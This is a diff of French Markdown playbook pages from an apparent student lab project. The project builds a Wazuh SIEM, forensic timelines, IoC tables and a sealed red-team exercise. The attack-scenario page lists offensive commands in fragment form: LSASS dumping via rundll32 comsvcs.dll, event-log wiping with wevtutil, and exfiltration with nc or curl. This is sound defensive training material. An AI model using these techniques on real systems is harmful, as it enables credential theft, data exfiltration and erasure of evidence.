+> **Rapport :** §6 Analyse détaillée.
+
+> [!tip] 💾 COMMIT
+> **Branche :** `louki/pc3-disque` · **Fichiers :** `forensique/disque-*.md`, `forensique/fichiers-suspects.md`, `forensique/reports/disk/**/*.txt|csv`, `tools/secucorp-webshell.yar`
+> **Message :** `docs(forensique): artefacts Windows et Linux, fichiers suspects`
+
+Démonter à la fin : `sudo umount /mnt/pcuser /mnt/srvweb && sudo vgchange -an ubuntu-vg && sudo losetup -D`.
+
+
+==================== ./02-Playbook/PC4-Timeline-IoC.md ====================
+
+---
+titre: PC4 — Chronologie unifiée et indicateurs de compromission (C4, C5)
+tags: [forensique, playbook, PC4, timeline, ioc, stix]
+---
+
+# PC4 — Timeline et IoC (parties C4 et C5, jalon J6)
+
+**Responsable :** Louki (construction à l'aveugle) · **Relecteur :** Soufiane (vérification après révélation, réinjection des IoC dans Wazuh avec Louki)
+**Prérequis :** constats `M-nn` ([[PC2-Analyse-memoire]]), `D-nn` ([[PC3-Analyse-disque]]), requêtes `Q-nn` ([[PB-Triage-investigation]]).
+
+Modèles fournis dans ce coffre : `04-Livrables/modeles/timeline.csv`, `ioc.csv`, `ioc_to_stix.py`, `secucorp_ioc_rules.xml`. Détail des colonnes : [[Modeles-timeline-IoC]].
+
+---
+
+## PC4-1 — Produire les sous-timelines
+
+| Source | Outil | Commande / méthode | Sortie |
+|---|---|---|---|
+| SIEM | Wazuh | export CSV de `wazuh-archives-*` filtré sur les machines et IP impliquées, plage de l'incident | `tl_siem.csv` |
+| Mémoire | Volatility 3 | `timeliner` ([[PC2-Analyse-memoire#PC2-6 — Timeline mémoire]]) | `memoire_timeline.csv` |
+| Disque Windows | Plaso | voir ci-dessous | `tl_pc-user.csv` |
+| Disque Linux | Plaso | idem sur `EV-006` | `tl_srv-web.csv` |
+| Journaux Windows | Hayabusa | `csv-timeline` ([[PC3-Analyse-disque#PC3-2 — Artefacts Windows]]) | `hayabusa.csv` |
+| Réseau | Zeek / tshark | `conn.log` de `EV-003`, ou `tshark -r … -q -z conv,ip` | `tl_reseau.csv` |
+
+```bash
+# [forensic] Plaso — ⚠ À VÉRIFIER : selon la version, l'option s'écrit --storage_file ou --storage-file
+cd /evidence/reports/plaso
+log2timeline.py --storage_file pc-user.plaso /evidence/work/EV-005_pc-user_disk_20261215_WORK.raw
+psort.py -o dynamic -w tl_pc-user.csv pc-user.plaso "date > '2026-12-14 00:00:00' AND date < '2026-12-17 00:00:00'"
+sha256sum *.plaso *.csv > SHA256SUMS
+```
+
+Plaso traite d'un coup Prefetch, Amcache, registre, EVTX, MFT, LNK… Compter plusieurs heures pour un disque Windows de 60 Go : le lancer le soir.
+
+> [!note] Timesketch
+> Le sujet propose Plaso/Timesketch **ou un tableur**. Timesketch demande Docker et plusieurs Go de RAM, que la station n'a pas : on choisit le **tableur** (écart E-04, [[Registre-ecarts]]). Le fichier Plaso reste importable dans Timesketch plus tard.
+
+---
+
+## PC4-2 — Timeline unifiée
+
+Ne pas fusionner des millions de lignes : la timeline unifiée ne contient que les **événements significatifs**, chacun **prouvé** par une ligne d'une sous-timeline.
+
+1. Ouvrir `timeline.csv` (modèle) dans un tableur, une ligne par événement.
+2. Pour chaque constat `Q-nn`, `M-nn`, `D-nn` et chaque alerte VP : une ligne avec heure UTC, **fuseau d'origine de la source**, source, machine, compte, phase, description, MITRE, preuve (`EV-nnn`), artefact ou requête, capture, confiance.
+3. Trier par heure. Chercher les **trous** : une connexion réussie sans accès initial avant elle, un fichier qui apparaît sans processus qui l'écrit → retourner dans les sous-timelines.
+4. Croiser : chaque étape importante devrait être vue par **au moins deux sources** (ex. webshell = FIM + `access.log` + MFT ext4). Indiquer la confiance : haute (≥ 2 sources), moyenne (1 source directe), faible (déduction).
+
+### Phases du sujet
+
+| Phase | Exemples d'événements qui la marquent |
+|---|---|
+| Reconnaissance | balayage Zeek, requêtes 404 en série |
+| Accès initial | première requête d'exploitation réussie, première connexion valide |
+| Exécution | premier processus lancé par l'attaquant |
+| Persistance | tâche, service, cron, clé, compte créés |
+| Élévation de privilèges | ajout à un groupe, `sudo`, 4672 nouveau |
+| Mouvement latéral | 4624 type 3/10 vers une autre machine, service PsExec |
+| Exfiltration | gros volume sortant vers EXT |
+| Impact | fichiers modifiés, comptes verrouillés, défiguration |
+
+### Schéma pour le rapport (§7)
+
+```mermaid
+gantt
+  title INC-2026-001 — chronologie (exemple à remplacer)
+  dateFormat  YYYY-MM-DDTHH:mm
+  axisFormat  %H:%M
+  section srv-web
+  Reconnaissance        :a1, 2026-12-15T13:58, 25m
+  Accès initial (web)   :crit, a2, 2026-12-15T14:30, 5m
+  section pc-user
+  Exécution / persistance :a3, 2026-12-15T15:02, 30m
+  section srv-ad
+  Mouvement latéral     :a4, 2026-12-15T15:40, 20m
+  section Réseau
+  Exfiltration          :crit, a5, 2026-12-15T16:20, 15m
+```
+
+> [!example] 📸 CAPTURE `PC4-2-01` — Timeline triée
+> **Quoi :** le tableur filtré sur la plage de l'incident, colonnes visibles.
+> **Fichier :** `captures/PC4/PC4-2-01_hote-louki_AAAAMMJJ_louki.png`
+> **Rapport :** §7 Chronologie.
+
+---
+
+## PC4-3 — Tableau des IoC (C5, livrable L5)
+
+Modèle `ioc.csv`, colonnes du sujet (**Type, Valeur, Source de la preuve, Contexte**) + identifiant, preuve, première/dernière vue, MITRE, confiance, action SIEM. Types minimum attendus : IP, hash SHA-256, nom de fichier/chemin, compte utilisateur, clé de registre/tâche.
+
+Conversion STIX 2.1 (format accepté pour L5) :
+
+```bash
+# [PC de Louki]
+pip install stix2
+python3 ioc_to_stix.py ioc.csv livrables/L5/ioc_INC-2026-001_stix.json
+sha256sum livrables/L5/* > livrables/L5/SHA256SUMS
+```
+
+---
+
+## PC4-4 — Gel de l'investigation, puis révélation
+
+Quand timeline, IoC, constats mémoire et disque sont commités :
+
+```bash
+git tag -a investigation-gelee -m "Conclusions de Louki avant révélation du scénario" && git push --tags
+```
+
+Soufiane procède alors à la révélation ([[PS-Scenario-attaque#5. Révélation (après le tag investigation-gelee)]]). Toute correction de la timeline **après** ce tag est faite dans une colonne ou un fichier séparé (`timeline_apres_revelation.csv`) : on garde la trace de ce que l'investigation avait trouvé seule.
+
+---
+
+## PC4-5 — Réinjecter les IoC dans Wazuh et vérifier qu'ils se déclenchent
+
+**Responsables :** Louki et Soufiane · Après le confinement et la restauration ([[PB-Triage-investigation#PB-3 — Réponse initiale : confinement proposé (B3)]]).
+
+### Listes CDB
+
+```bash
+# [siem]
+echo "10.20.99.66:attaquant INC-2026-001" | sudo tee /var/ossec/etc/lists/secucorp-ioc-ip
+echo "<sha256 du webshell>:webshell INC-2026-001" | sudo tee /var/ossec/etc/lists/secucorp-ioc-hash
+sudo chown wazuh:wazuh /var/ossec/etc/lists/secucorp-ioc-*
+```
+
+Dans `/var/ossec/etc/ossec.conf`, section `<ruleset>` :
+
+```xml
+<list>etc/lists/secucorp-ioc-ip</list>
+<list>etc/lists/secucorp-ioc-hash</list>
+```
+
+### Règles
+
+Copier `secucorp_ioc_rules.xml`, remplacer chaque `EXEMPLE` par l'IoC réel, puis :
+
+```bash
+sudo cp secucorp_ioc_rules.xml /var/ossec/etc/rules/ && sudo chown wazuh:wazuh /var/ossec/etc/rules/secucorp_ioc_rules.xml
+sudo /var/ossec/bin/wazuh-analysisd -t && sudo systemctl restart wazuh-manager
+```
+
+### Vérification (exigée par le sujet)
+
+| IoC | Test de déclenchement contrôlé | Règle attendue |
+|---|---|---|
+| IP | depuis `attacker`, `curl http://10.20.0.20/` (lever temporairement C-01 ou tester **avant** de l'appliquer) | 100201, 100209 |
+| Hash | sur `srv-web` restauré, recréer **une copie inerte** du webshell (même contenu, droits 000) dans la racine web, puis la supprimer | 100202, 100111 |
+| Nom de fichier | `touch /var/www/html/<nom>.php` puis suppression | 100203 |
+| Compte | une ouverture de session ratée avec le compte (désactivé) | 100204 |
+| Tâche / registre | recréer une tâche ou une clé **vide** du même nom sur `pc-user`, puis la supprimer | 100206 / 100205 |
+
+> [!example] 📸 CAPTURE `PC4-5-01` à `PC4-5-05` — Les IoC se déclenchent
+> **Quoi :** chaque alerte 1002xx dépliée, heure visible.
+> **Fichier :** `captures/PC4/PC4-5-0n_siem_AAAAMMJJ_louki.png`
+> **Rapport :** §9 Indicateurs de compromission.
+
+> [!tip] 💾 COMMIT
+> **Branche :** `louki/pc4-timeline-ioc` · **Fichiers :** `livrables/L4/timeline_INC-2026-001.csv` (+ `.xlsx`), `livrables/L5/ioc.csv`, `livrables/L5/ioc_INC-2026-001_stix.json`, `siem/wazuh/rules/secucorp_ioc_rules.xml`, `siem/wazuh/lists/*`
+> **Message :** `feat(ioc): timeline unifiée, IoC STIX et règles 1002xx vérifiées`
+
+
+==================== ./02-Playbook/PS-Scenario-attaque.md ====================
+
+---
+titre: PS — Scénario d'attaque (règles du jeu de l'équipe rouge)
+tags: [siem, playbook, scenario, redteam]
+---
+
+# PS — Scénario d'attaque (jalon J4)
+
+**Responsable :** Soufiane **seul** · **Témoin du scellement :** Louki (il vérifie le hash, pas le contenu)
+**Prérequis :** tag Git `j3-siem-pret` posé par Louki ([[PA4-Tableau-de-bord-SOC#PA4-3 — Export (livrable L3)]]).
+
+> [!danger] Louki : lire seulement les sections 1, 2 et 5
+> Les sections 3 et 4 donnent un **catalogue** de techniques possibles, pas le scénario. Le vrai scénario (lesquelles, dans quel ordre, avec quels comptes, fichiers et horaires) n'existe que dans le fichier privé de Soufiane. Plus Louki en devine, moins l'investigation vaut.
+
+---
+
+## 1. Pourquoi ce dispositif
+
+Le sujet prévoit un scénario « exécuté par l'enseignant » et inconnu des étudiants. Ici un membre de l'équipe le joue : il faut **prouver** que l'analyste ne le connaissait pas et que le scénario n'a pas été réécrit après coup pour coller aux résultats. C'est l'écart **E-02** de [[Registre-ecarts]].
+
+| Garantie | Moyen |
+|---|---|
+| Le scénario est fixé **avant** l'attaque | son SHA-256 est commité et tagué (`scenario-scelle`) avant le premier paquet |
+| Le déroulé réel est fixé **juste après** l'attaque | le journal horodaté de Soufiane est haché et commité dès la fin de l'attaque |
+| L'analyste ne le connaît pas | les deux fichiers restent hors du dépôt jusqu'au tag `investigation-gelee` posé par Louki |
+| Le contenu n'a pas changé | à la révélation, n'importe qui recalcule les deux SHA-256 et les compare aux commits |
+
+## 2. Règles du jeu (connues des deux)
+
+1. **Tout reste dans le labo.** Cibles autorisées : `srv-web`, `srv-ad`, `pc-user`. **Hors périmètre :** `siem`, `lab-gw`, `forensic`, les PC hôtes, la box, tout ce qui est hors `10.20.0.0/24`.
+2. **Aucun vrai logiciel malveillant.** Seulement les outils de Kali et des scripts écrits par Soufiane. Pas de binaire téléchargé sur Internet pendant l'attaque (de toute façon impossible : fenêtre fermée).
+3. **Couverture des phases** demandées par le sujet (C4) : reconnaissance, accès initial, exécution, persistance, élévation de privilèges, mouvement latéral, exfiltration, impact. Au moins **5 des 8**, dont obligatoirement accès initial, persistance et exfiltration.
+4. **Au moins une machine Windows compromise** (pour l'image mémoire et disque de [[PC1-Acquisition-preuves]]) **et** `srv-web` compromis.
+5. **Impact réversible** sur des données **fictives** uniquement (le partage `C:\Partage`, la page DVWA, des comptes de test). Instantanés `J0-reference` disponibles pour tout restaurer.
+6. **Bruit légitime** : glisser 2 ou 3 actions d'administration normales pendant la fenêtre d'attaque (création d'un compte avec un vrai motif, tâche de sauvegarde…), notées `BRUIT` dans le journal. Elles doivent produire des alertes : c'est ce qui rend le **tri des faux positifs** (B1) réel.
+7. **Durée** : entre 1 h et 4 h, d'une traite ou en plusieurs sessions sur 1 à 3 jours (plus réaliste : le sujet parle de « quelques jours » de comportements anormaux).
+8. **Silence** : Soufiane n'annonce ni le début ni les techniques. Il dit seulement « terminé » à la fin. Louki ne regarde pas l'écran de Soufiane.
+
+## 3. Catalogue de techniques possibles (menu, pas scénario)
+
+| Phase | Exemples de techniques | Outils (Kali / Windows natifs) | Ce qui devrait détecter |
+|---|---|---|---|
+| Reconnaissance | balayage de ports et services, énumération web | `nmap`, `nikto`, `gobuster`, `whatweb` | Zeek, `access.log` (100110 partiellement) |
+| Accès initial | injection SQL DVWA, upload de webshell, injection de commande, brute force SSH, mot de passe réutilisé | navigateur, `sqlmap`, `hydra`, `curl` | 100110, 100111, 100135, 100101, 100103 |
+| Exécution | commandes via webshell, PowerShell encodé, WMI | webshell PHP maison, `powershell -enc` | 100135, 100106, 100132 |
+| Persistance | cron, clé SSH, compte local/AD, tâche planifiée, service, clé Run | `crontab`, `useradd`, `schtasks`, `sc`, `reg` | 100134, 100131, 100104, 100133, 100136, 100109 |
+| Élévation de privilèges | sudo mal configuré, ajout à un groupe privilégié, identifiants trouvés en clair | `sudo -l`, `net group /add` | 100105 |
+| Accès aux identifiants | mot de passe dans la base DVWA, dans un fichier, vidage de LSASS | `sqlmap`, `rundll32 comsvcs.dll MiniDump` | Sysmon 10 collecté mais **aucune règle dédiée** : un trou de détection que l'analyse mémoire peut révéler |
+| Reconnaissance interne | énumération AD, utilisateurs, groupes | `whoami`, `net`, `nltest`, `impacket` | 100107, 100108 |
+| Mouvement latéral | SMB/PsExec, WinRM, RDP avec un compte volé, SSH vers une autre machine | `impacket-psexec`, `impacket-wmiexec`, `evil-winrm`, `xfreerdp` | 100109 (service PsExec), 4624 type 3/10 |
+| Exfiltration | copie du partage fictif vers `attacker` | `scp`, `nc`, `curl -T`, `Invoke-WebRequest -Method Post` | 100113, Zeek |
+| Évasion | effacement de journaux | `wevtutil cl`, `Clear-EventLog` | 100112, 100137 |
+| Impact | modification ou « chiffrement » des fichiers fictifs, verrouillage de comptes, défiguration DVWA | script PowerShell/bash maison | FIM, 4740 (pas de règle dédiée) |
+
+> [!note] Microsoft Defender
+> Defender bloquera certains outils (vidage de LSASS, certains modules impacket). Soufiane choisit : le laisser actif (plus réaliste, il produit ses propres événements) ou le désactiver sur une machine. Dans le second cas, l'écrire dans le scénario scellé : l'analyste le découvrira (événement 5001) et ce sera un constat du rapport.
+
+## 4. Procédure de Soufiane
+
+### 4.1 Écrire le scénario (privé)
+
+Fichier `scenario.md`, **hors du dépôt** (dossier privé de Soufiane), avec pour chaque étape : phase, technique MITRE, commande exacte, machine, compte, IoC attendus, règle qui devrait sonner. Les mots de passe faibles choisis pour les comptes AD sont dans le groupe « Rouge » de KeePassXC.
+
+### 4.2 Sceller avant l'attaque
+
+```bash
+# [PC de Soufiane]
+sha256sum scenario.md
+```
+```bash
+# dans le dépôt
+echo "<hash>  scenario.md" > redteam/scenario.sha256
+git add redteam/scenario.sha256 && git commit -m "chore(redteam): scellement du scénario" && git tag scenario-scelle && git push --tags
+```
+
+Louki vérifie que le commit et le tag existent et que l'heure du commit précède la première alerte de l'attaque. C'est **tout** ce qu'il voit.
+
+### 4.3 Pendant l'attaque : journal de vérité terrain
+
+Fichier `journal-rouge.md` (privé), une ligne par action, **heure UTC lue sur `attacker`** (`date -u`) :
+
+```text
+2026-12-15T14:02:10Z | attacker → srv-web | Reconnaissance | nmap -sV 10.20.0.20 | T1046
+2026-12-15T14:20:33Z | BRUIT | srv-ad | création légitime du compte stagiaire.x (ticket fictif #42)
+```
+
+Garder aussi l'historique du terminal Kali (`script -t 2>timing.log session.log`, ou l'historique de zsh) : il sera joint à la révélation.
+
+### 4.4 Sceller juste après
+
+```bash
+sha256sum journal-rouge.md session.log
+# → redteam/journal-rouge.sha256, commit « chore(redteam): scellement du journal d'attaque », tag attaque-terminee
+```
+
+Puis dire à Louki : **« terminé »**. Ne **rien** éteindre ni nettoyer : les machines restent dans l'état compromis pour l'acquisition.
+
+## 5. Révélation (après le tag investigation-gelee)
+
+1. Louki pose le tag `investigation-gelee` sur un commit qui contient sa timeline, ses IoC et ses conclusions ([[PC4-Timeline-IoC]]).
+2. Soufiane commite `scenario.md`, `journal-rouge.md`, `session.log` dans `redteam/`.
+3. Les deux recalculent les SHA-256 et comparent aux fichiers `.sha256` scellés. Capture 📸 `PS-5-01`.
+4. Ensemble, remplir le tableau **« Joué / Détecté / Retrouvé en forensique »** (une ligne par action du journal rouge). Il nourrit les sections 6.6 (vérification), 8 (MITRE), 12 (recommandations) et 13 (leçons apprises) du rapport : chaque action non détectée devient une règle à créer.
+
+| Heure (UTC) | Action jouée | MITRE | Alerte SIEM ? | Trouvée par Louki ? | Par quelle preuve | Écart et règle à créer |
+|---|---|---|---|---|---|---|
+| | | | | | | |
+
+> [!tip] 💾 COMMIT (après révélation seulement)
+> **Branche :** `soufiane/revelation` · **Fichiers :** `redteam/*`, `investigation/joue-vs-detecte.md`
+> **Message :** `docs(redteam): révélation du scénario et comparaison joué / détecté`
+
+
+==================== ./03-Equipe/Depot-GitHub.md ====================
+
+---
+titre: Dépôt GitHub
+tags: [siem, equipe, git]
+---
+
+# Dépôt GitHub `secucorp-siem-forensique` (privé)
+
+## 1. Règles
+
+- Dépôt **privé**. Ajouter l'enseignant en lecture si demandé.
+- `main` protégée : fusion **uniquement** par Pull Request relue par l'autre membre.
+- Une branche par étape : `<prenom>/<id>-<sujet>` (ex. `louki/pa3-regles`).
+- Messages : voir [[Conventions-captures-commits#3. Les commits 💾]].
+- Tags jalons : `j3-siem-pret`, `scenario-scelle`, `attaque-terminee`, `investigation-gelee`, `rendu-final`.
+- **Jamais dans Git** : images disque et mémoire, pcap volumineux, secrets, webshell actif, scénario avant révélation.
+
+## 2. Arborescence
+
+```text
+secucorp-siem-forensique/
+├── README.md                      # présentation, membres, schéma, comment naviguer
+├── .gitignore
+├── .github/
+│   ├── CODEOWNERS
+│   ├── pull_request_template.md
+│   └── ISSUE_TEMPLATE/tache.md
+├── docs/                          # copie de ce coffre Obsidian
+├── infra/
+│   ├── vms.md                     # inventaire daté des VM
+│   ├── wireguard-public-keys.md   # clés PUBLIQUES uniquement
+│   ├── lab-gw/                    # nftables.conf, wg0.conf.example, chrony.conf
+│   └── ad/creation-domaine.ps1
+├── siem/
+│   ├── install/installation.md
+│   ├── wazuh/
+│   │   ├── manager/ossec.conf     # sans secret
+│   │   ├── shared/{windows,dc,linux-web,network}/agent.conf
+│   │   ├── rules/secucorp_rules.xml, secucorp_ioc_rules.xml
+│   │   └── lists/secucorp-ioc-ip, secucorp-ioc-hash
+│   ├── sysmon/{sysmonconfig.xml,README.md}
+│   ├── windows/{gpo-secucorp-audit.html,auditpol-pc-user.txt}
+│   ├── linux/secucorp.rules       # auditd
+│   ├── network/{zeek-local.zeek,pcap-labo.service}
+│   ├── dashboard/soc-secucorp.ndjson
+│   ├── validation-sources.md
+│   └── tests-regles.md
+├── redteam/
+│   ├── scenario.sha256            # avant l'attaque
+│   ├── journal-rouge.sha256       # juste après
+│   └── (scenario.md, journal-rouge.md, session.log : après investigation-gelee)
+├── investigation/
+│   ├── incident.md, triage.md, requetes.md, comptes.md, machines.md, confinement.md
+│   ├── joue-vs-detecte.md         # après révélation
+│   └── SHA256SUMS
+├── forensique/
+│   ├── registre-preuves.md
+│   ├── custody/EV-001.md … EV-006.md, SHA256_*.txt
+│   ├── memoire-EV-001.md, disque-EV-005.md, disque-EV-006.md, fichiers-suspects.md
+│   └── reports/{vol,disk,plaso}/  # sorties TEXTE des outils + SHA256SUMS
+├── tools/{secucorp-webshell.yar,ioc_to_stix.py}
+├── captures/
+│   ├── INDEX.md                   # ID, fichier, section du rapport, auteur
+│   └── P0/ PA1/ PA2/ PA3/ PA4/ PB/ PC1/ PC2/ PC3/ PC4/ PS/
+├── rapport/                       # sources du rapport (Markdown ou .docx) + figures
+├── livrables/
+│   ├── L1/  rapport_INC-2026-001.pdf
+│   ├── L2/  documentation_SIEM.pdf
+│   ├── L3/  secucorp_rules.xml, wazuh-shared-agent-conf.tgz, soc-secucorp.ndjson, SHA256SUMS
+│   ├── L4/  timeline_INC-2026-001.csv (+ .xlsx)
+│   ├── L5/  ioc.csv, ioc_INC-2026-001_stix.json, SHA256SUMS
+│   ├── L6/  fiches_tracabilite.pdf, SHA256 avant/après
+│   └── L7/  soutenance.pdf (ou .pptx)
+└── journal-de-bord.md
+```
+
+## 3. `.gitignore`
+
+```gitignore
+# Preuves binaires : seulement leurs hashes vont dans Git
+*.vmdk
+*.vmem
+*.vmss
+*.vmsn
+*.raw
+*.dd
+*.E01
+*.mem
+*.dmp
+*.pcap
+*.pcapng
+*.plaso
+*.tar
+*.tgz
+!livrables/L3/*.tgz
+forensique/reports/**/dumps/
+evidence/
+
+# Secrets
+*.key
+*.kdbx
+authd.pass
+wazuh-install-files.tar
+wazuh-passwords.txt
+.env
+
+# Fichiers malveillants récupérés
+suspects/
+*.php.bin
+
+# Système
+.DS_Store
+Thumbs.db
+.obsidian/workspace*.json
+```
+
+Ajouter un contrôle de secrets avant chaque push (gitleaks) :
+
+```bash
+gitleaks detect --source . --no-banner && echo "aucun secret détecté"
+```
+
+## 4. `CODEOWNERS`
+
+```text
+/infra/lab-gw/        @<github-louki>
+/siem/                @<github-louki>
+/infra/ad/            @<github-soufiane>
+/siem/windows/        @<github-soufiane>
+/siem/sysmon/         @<github-soufiane>
+/redteam/             @<github-soufiane>
+/forensique/custody/  @<github-soufiane> @<github-louki>
+/rapport/             @<github-louki> @<github-soufiane>
+```
+Remplacer `<github-…>` par les identifiants GitHub réels.
+
+## 5. Modèle de Pull Request (`.github/pull_request_template.md`)
+
+```markdown
+## Tâche
+T-xx — titre (issue #)
+
+## Ce qui change
+-
+
+## Preuves
+- Captures : `captures/…`
+- Hash / sorties : …
+
+## Vérifications du relecteur
+- [ ] Aucun secret, aucune image disque/mémoire
+- [ ] Les heures sont en UTC
+- [ ] Chaque affirmation renvoie à une preuve
+- [ ] (avant `investigation-gelee`) rien ne révèle le scénario d'attaque
+```
+
+## 6. Modèle d'issue (`.github/ISSUE_TEMPLATE/tache.md`)
+
+```markdown
+---
+name: Tâche
+about: Une ligne du backlog
+labels: tache
+---
+**ID :** T-xx   **Jalon :** Jx   **Responsable :**   **Relecteur :**
+**Dépend de :**
+**Critère d'acceptation :**
+**Preuve attendue :**
+```
+
+
+==================== ./03-Equipe/Taches-par-membre.md ====================
+
+---
+titre: Tâches par membre (backlog)
+tags: [siem, equipe, backlog]
+---
+
+# Tâches par membre
+
+Chaque tâche a un **responsable** (R), un **relecteur** (V) qui valide la Pull Request, ses **dépendances**, un **critère d'acceptation** vérifiable et la **preuve** attendue. Une tâche = une issue GitHub (modèle dans [[Depot-GitHub]]).
+
+L = Louki · S = Soufiane Majd
+
+## Répartition en un coup d'œil
+
+| | Louki | Soufiane |
+|---|---|---|
+| Construction | hub réseau, SIEM, collecte centralisée, règles, tableau de bord, station forensique | AD, poste, DVWA, Sysmon, GPO d'audit, agents de ses VM |
+| Incident | investigation **à l'aveugle** : triage, pivots, mémoire, disque, timeline, IoC | attaque scellée, bruit légitime, acquisition des preuves, garde des originaux |
+| Après révélation | correction de la timeline (fichier séparé) | joué / détecté, MITRE, impact, confinement, recommandations |
+| Rapport | §3, §4, §5, §6, §7, §9, annexe L2 | §2, §8, §10, §11, §12, annexe L6 |
+| Commun | §1 Résumé exécutif, §13 Leçons apprises, §14 Annexes, soutenance | |
+
+---
+
+## J0 — Préparation
+
+| ID | Tâche | R | V | Dépend de | Critère d'acceptation | Preuve |
+|---|---|---|---|---|---|---|
+| T-01 | Créer le dépôt privé, arborescence, `.gitignore`, protection de `main` | L | S | — | PR impossible à fusionner sans relecture | capture des règles de branche |
+| T-02 | Coffre KeePassXC partagé, groupes « Bleu » et « Rouge » | S | L | — | Louki n'a pas les entrées « Rouge » ouvertes (règle d'honneur, écrite dans le journal) | journal de bord |
+| T-03 | Télécharger et hacher les ISO | L+S | — | — | hash = hash éditeur | `P0-1-01` |
+| T-04 | Créer `lab-gw`, `siem`, `forensic` | L | S | T-03 | VM démarrent, tailles conformes | `infra/vms.md` |
+| T-05 | Créer `srv-ad`, `pc-user`, `srv-web`, `attacker` | S | L | T-03 | idem | `infra/vms.md` |
+| T-06 | Hub WireGuard + nftables + redirection box | L | S | T-04 | `wg show` montre les 7 peers | `P0-3-01` |
+| T-07 | Peers WireGuard des VM de Soufiane, kill-switch Windows | S | L | T-06 | ping de chaque VM vers `10.20.0.1` | captures `ping` |
+| T-08 | UTC + NTP sur toutes les VM | L+S | — | T-07 | écart < 1 s entre VM | `P0-6-01` |
+| T-09 | Domaine `secucorp.local`, OU, comptes fictifs, partage | S | L | T-07 | `pc-user` joint, session `a.benali` ouverte | `P0-7-01` |
+| T-10 | DVWA, SSH par mot de passe sur `srv-web` | S | L | T-07 | DVWA en niveau `low` accessible depuis `attacker` | `P0-8-01` |
+| T-11 | Test d'isolation, instantanés `J0-reference` | L | S | T-06…T-10 | aucune VM n'atteint Internet ; drop journalisé | `P0-10-01` |
+| T-12 | Envoyer le registre des écarts à l'enseignant | L | S | — | réponse reçue et notée | [[Registre-ecarts]] |
+
+## J1-J3 — Partie A (SIEM)
+
+| ID | Tâche | R | V | Dépend de | Critère d'acceptation | Preuve |
+|---|---|---|---|---|---|---|
+| T-13 | Installer Wazuh tout-en-un, sécuriser | L | S | T-11 | 4 services actifs ; mot de passe changé | `PA1-1-01` |
+| T-14 | Activer l'archivage `wazuh-archives-*` | L | S | T-13 | événements non alertés visibles dans *Discover* | `PA1-3-01` |
+| T-15 | Agents `srv-web`, `srv-ad`, `pc-user` | S | L | T-13 | agents actifs, bons groupes | `PA1-6-01` |
+| T-16 | Agent `lab-gw` | L | S | T-13 | agent actif | `PA1-6-01` |
+| T-17 | Sysmon sur `srv-ad` et `pc-user` | S | L | T-15 | événements Sysmon 1 dans Wazuh | `PA2-7-02` |
+| T-18 | GPO `SecuCorp-Audit` (audit avancé, 4688 + ligne de commande, PowerShell) | S | L | T-09 | `auditpol` conforme ; 4104 visibles | `PA2-2-01` |
+| T-19 | `agent.conf` des 4 groupes | L | S | T-15, T-16 | `verify-agent-conf` OK | commit |
+| T-20 | auditd sur `srv-web` | S | L | T-10 | `auditctl -l` liste les 13 règles | commit |
+| T-21 | Zeek + rsyslog sur `lab-gw` | L | S | T-16 | `conn.log` dans Wazuh | `PA2-7-09` |
+| T-22 | Capture réseau continue | L | S | T-21 | service `pcap-labo` actif, rotation OK | capture `systemctl` |
+| T-23 | Valider les 10 sources | L | S | T-17…T-22 | 10 lignes ✅ dans `siem/validation-sources.md` | `PA2-7-01…10` |
+| T-24 | Fermer la fenêtre d'installation | L | S | T-23 | `masquerade` absent, `curl` échoue | `P0-4-01` |
+| T-25 | Déployer les règles 1001xx | L | S | T-23 | `wazuh-analysisd -t` OK | commit |
+| T-26 | Raccorder les règles ⚠ (100131, 100134, 100135) | L | S | T-25 | elles apparaissent en *Phase 3* du test de règles | capture Ruleset test |
+| T-27 | Exécuter la campagne de tests PA3-5 | S | L | T-25 | 12 détections ✅ ; plage notée au journal | `siem/tests-regles.md` |
+| T-28 | Captures des 12 détections + vue MITRE | L | S | T-27 | 13 captures | `PA3-5-01…13` |
+| T-29 | Tableau de bord SOC SecuCorp (7 visualisations) | L | S | T-27 | les 4 éléments exigés présents | `PA4-2-01` |
+| T-30 | Exports L3 (règles, `agent.conf`, `.ndjson`) + test de réimport | L | S | T-28, T-29 | réimport fonctionne ; SHA256SUMS | `livrables/L3/` |
+| T-31 | Instantané `siem-J3-regles-validees`, tag `j3-siem-pret` | L | S | T-30 | tag poussé | capture |
+
+## J4 — Attaque
+
+| ID | Tâche | R | V | Dépend de | Critère d'acceptation | Preuve |
+|---|---|---|---|---|---|---|
+| T-32 | Écrire le scénario privé (≥ 5 phases dont accès initial, persistance, exfiltration) | S | — | T-31 | conforme aux règles du jeu | `scenario.md` (révélé en J6) |
+| T-33 | Sceller le scénario (hash, tag `scenario-scelle`) | S | L (témoin du hash) | T-32 | commit antérieur à la 1ʳᵉ action | tag |
+| T-34 | Jouer l'attaque + bruit légitime, tenir le journal rouge | S | — | T-33 | journal horodaté UTC, `session.log` | sceaux |
+| T-35 | Sceller le journal (tag `attaque-terminee`), dire « terminé » | S | L (témoin) | T-34 | hash commité, VM laissées en l'état | tag |
+
+## J5 — Partie B + acquisition
+
+| ID | Tâche | R | V | Dépend de | Critère d'acceptation | Preuve |
+|---|---|---|---|---|---|---|
+| T-36 | Ouvrir `INC-2026-001`, extraire et hacher les alertes | L | S* | T-35 | CSV haché | `investigation/` |
+| T-37 | Triage VP / FP / TEST, priorisation | L | S* | T-36 | chaque FP justifié par écrit | `triage.md` |
+| T-38 | Pivots documentés `Q-nn` | L | S* | T-37 | chaque requête : texte + capture | `requetes.md`, `PB-2-nn` |
+| T-39 | Accès initial, comptes compromis, machines touchées | L | S* | T-38 | ≥ 2 preuves pour l'accès initial | `incident.md`, `comptes.md`, `machines.md` |
+| T-40 | Plan de confinement proposé (non appliqué) | L | S* | T-39 | ordre « acquisition d'abord » respecté | `confinement.md` |
+| T-41 | Préparer la station forensique (outils, symboles, disque, carte retirée) | L | S | avant J3 | `vol windows.info` fonctionne hors ligne sur une image de test | `PC1-1-01` |
+| T-42 | Acquisition mémoire `pc-user`, `srv-web` (suspension) + hash | S | L | T-39 | `.vmem` + `.vmss` hachés sur place | `PC1-3-01` |
+| T-43 | Acquisition disques + hash | S | L | T-42 | hash copie = hash source | `PC1-4` |
+| T-44 | Acquisition pcap et journaux SIEM | L | S | T-39 | archives hachées | `PC1-5` |
+| T-45 | Remise des preuves, contrôle à la réception, `chattr +i` | S → L | — | T-42…T-44 | hashes identiques | `PC1-7-01` |
+| T-46 | Copies de travail + hash | L | S | T-45 | `SHA256_work_avant.txt` | commit |
+| T-47 | Fiches de traçabilité EV-001…EV-006 | S | L | T-45 | une fiche par preuve, signée aux deux transferts | `forensique/custody/` |
